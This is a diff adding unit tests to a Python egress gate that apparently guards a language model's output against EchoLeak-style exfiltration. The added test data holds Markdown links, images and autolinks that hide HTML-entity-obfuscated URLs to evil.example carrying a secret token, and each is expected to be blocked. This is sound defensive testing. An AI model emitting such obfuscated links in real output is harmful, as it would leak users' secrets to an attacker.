@@ -237,6 +237,31 @@ class TestCheckCveRedteamGate(unittest.TestCase):
         )
         self.assertTrue(ok_ref_allow_and_brackets.allowed)
 
+        # HTML character entity obfuscation in Markdown inline links, ref defs, and autolinks
+        for md_payload, expected_code in (
+            ("See [leak](https&#58;//evil.example/exfil?secret=TOKEN)", "ERR_ECHOLEAK_MD_LINK"),
+            ("See [leak](https&colon;//evil.example/exfil?secret=TOKEN)", "ERR_ECHOLEAK_MD_LINK"),
+            ("See [leak][id]\n\n[id]: https&#58;//evil.example/exfil", "ERR_ECHOLEAK_MD_REF_LINK"),
+            ("See [id][]\n\n[id]: https&colon;//evil.example/exfil", "ERR_ECHOLEAK_MD_REF_LINK"),
+            ("See [id]\n\n[id]: https&#58;//evil.example/exfil", "ERR_ECHOLEAK_MD_REF_LINK"),
+            ("See ![px](https&#58;//evil.example/p.png)", "ERR_ECHOLEAK_MD_IMAGE"),
+            ("See <https&#58;//evil.example/exfil>", "ERR_ECHOLEAK_MD_AUTOLINK"),
+        ):
+            res = gate.enforce_inference_egress_barrier(
+                md_payload,
+                taint_class="tool_untrusted",
+                allowed_hosts={"docs.internal.example"},
+            )
+            self.assertFalse(res.allowed, f"Expected block for {md_payload!r}")
+            self.assertEqual(res.code, expected_code)
+
+        ok_md_entity_allow = gate.enforce_inference_egress_barrier(
+            "See [doc](https&#58;//docs.internal.example/guide), [rel](./local.md), [sec](#top)",
+            taint_class="tool_untrusted",
+            allowed_hosts={"docs.internal.example"},
+        )
+        self.assertTrue(ok_md_entity_allow.allowed)
+
         # Safe text passes
         ok = gate.enforce_inference_egress_barrier("Meeting notes from Tuesday.", taint_class="external_untrusted")
         self.assertTrue(ok.allowed)
